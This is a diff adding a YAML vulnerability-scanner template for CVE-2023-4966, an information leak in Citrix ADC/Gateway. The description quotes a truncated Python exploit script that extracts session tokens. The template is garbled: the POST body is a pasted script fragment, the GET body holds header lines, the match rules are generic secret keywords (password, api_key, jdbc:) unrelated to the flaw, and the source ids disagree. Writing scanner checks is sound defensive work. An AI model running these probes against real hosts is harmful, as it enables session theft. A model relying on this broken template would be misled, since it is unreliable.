@@ -1,0 +1,170 @@
+Id:
+VulnIde: 'vuln-Tss-5853'
+Name: 'Citrix ADC/Gateway 敏感信息泄漏漏洞（CVE-2023-4966）'
+CVEId: 'CVE-2023-4966'
+PrivilegeVuln: 0
+Enabled: true
+Level: medium
+RequestConfigs:
+  - Method: GET
+    Url: '/oauth/idp/.well-known/openid-configuration'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    PostData: |-
+      {rand_text_alpha}: {target_hostname}
+      Host: {payload}
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+  - Method: POST
+    Url: '/logon/LogonPoint/Authentication/GetUserName'
+    Headers: |-
+      Cookie: NSC_AAAC={{session}}
+      User-Agent: python-requests/2.25.1
+      Accept: */*
+    PostData: |-
+      """
+      # Send the HTTP request with SSL certificate verification disabled
+      response = requests.post(target_hostname, data=http_request, headers=headers, verify=verify_ssl)
+      # Extract the session token using regular expression
+      session_token_match = re.search(session_token_pattern, response.text)
+      if session_token_match:
+      session_token = session_token_match.group(1)
+      print(f"Session Token: {session_token}")
+      # Check for specific words in the response to determine if exploitation was successful
+      if "NSC_AAAC=" in response.text and '{"issuer":' in response.text:
+      print("This Target is Vulnerable to CVE-2023-4966: Sensitive information disclosure in NetScaler ADC and NetScaler Gateway")
+      else:
+      print("This Target is not Vulnerable to CVE-2023-4966")
+      if __name__ == "__main__":
+      main()
+      #UTE-2023-4966漏洞利用脚本
+      UTE-2023-4966 - NetScaler ADC和NetScaler Gateway内存泄漏漏洞利用
+      #用途：
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      password
+      username
+      database
+      jdbc:
+      mysql://
+      配置
+      password=
+      DB_PASSWORD
+      api_key
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-200'
+CvssScore: '6.5'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Citrix ADC/Gateway 敏感信息泄漏漏洞（CVE-2023-4966）
+  
+  【复现要点（语料节选）】
+  %3Ch1%3EUTE-2023-4966漏洞利用脚本%3C/h1%3E
+  %3Cp%3EUTE-2023-4966 - NetScaler ADC和NetScaler Gateway内存泄漏漏洞利用%3C/p%3E
+  %3Ch3%3E用途：%3C/h3%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Eusage: python banner.py
+  optional arguments:
+   -h, --help show this help message and exit
+   --target TARGET The Citrix ADC / Gateway target, excluding the protocol (e.g. 192.168.1.200)
+  %3C/pre%3E
+  %3Cbr%3E%3Cbr%3E%3Cbr%3E
+  # CVE-2023-4966 Exploit Script
+  CVE-2023-4966 - NetScaler ADC and NetScaler Gateway Memory Leak Exploit
+  # Usage:
+  ```
+  usage: python banner.py
+  optional arguments:
+    -h, --help       show this help message and exit
+    --target TARGET  The Citrix ADC / Gateway target, excluding the protocol (e.g. 192.168.1.200)
+  ```
+  #!/usr/bin/env python
+  # banner.py
+  import re
+  import requests
+  import random
+  import string
+  import urllib3
+  import argparse
+  # Disable InsecureRequestWarning
+  urllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)
+  def main():
+      # Create an argument parser
+      parser = argparse.ArgumentParser(description='Banner grabbing script for CVE-2023-4966')
+      
+      # Add an optional argument for the target
+      parser.add_argument('-t', '--target', help='The Citrix ADC / Gateway target, excludi
+  
+  【判定依据】响应体出现敏感信息特征（配置项/密码/连接串）即判定。
+  【语料来源】xsssql（xsssql/aid-10533）
+Solution: |-
+  关闭调试与详细错误输出，移除敏感配置/备份文件，最小化接口返回字段。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=110533
+  https://github.com/0xKayala/CVE-2023-4966
+PocType: yaml
+PocNum: 2
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Citrix ADC/Gateway 敏感信息泄漏漏洞（CVE-2023-4966）
+    Description: |
+      【语料描述】Citrix ADC/Gateway 敏感信息泄漏漏洞（CVE-2023-4966）
+      
+      【复现要点（语料节选）】
+      %3Ch1%3EUTE-2023-4966漏洞利用脚本%3C/h1%3E
+      %3Cp%3EUTE-2023-4966 - NetScaler ADC和NetScaler Gateway内存泄漏漏洞利用%3C/p%3E
+      %3Ch3%3E用途：%3C/h3%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Eusage: python banner.py
+      optional arguments:
+       -h, --help show this help message and exit
+       --target TARGET The Citrix ADC / Gateway target, excluding the protocol (e.g. 192.168.1.200)
+      %3C/pre%3E
+      %3Cbr%3E%3Cbr%3E%3Cbr%3E
+      # CVE-2023-4966 Exploit Script
+      CVE-2023-4966 - NetScaler ADC and NetScaler Gateway Memory Leak Exploit
+      # Usage:
+      ```
+      usage: python banner.py
+      optional arguments:
+        -h, --help       show this help message and exit
+        --target TARGET  The Citrix ADC / Gateway target, excluding the protocol (e.g. 192.168.1.200)
+      ```
+      #!/usr/bin/env python
+      # banner.py
+      import re
+      import requests
+      import random
+      import string
+      import urllib3
+      import argparse
+      # Disable InsecureRequestWarning
+      urllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)
+      def main():
+          # Create an argument parser
+          parser = argparse.ArgumentParser(description='Banner grabbing script for CVE-2023-4966')
+          
+          # Add an optional argument for the target
+          parser.add_argument('-t', '--target', help='The Citrix ADC / Gateway target, excludi
+      
+      【判定依据】响应体出现敏感信息特征（配置项/密码/连接串）即判定。
+      【语料来源】xsssql（xsssql/aid-10533）
+    Solution: |
+      关闭调试与详细错误输出，移除敏感配置/备份文件，最小化接口返回字段。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Sensitive Information Disclosure (xsssql aid-10533)
+    Description: |
+      [Corpus] Sensitive Information Disclosure in the component described by the article (aid-10533). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Disable debug and verbose errors, remove sensitive config/backup files, and minimize fields returned by APIs.
+    AffectedProducts: ""
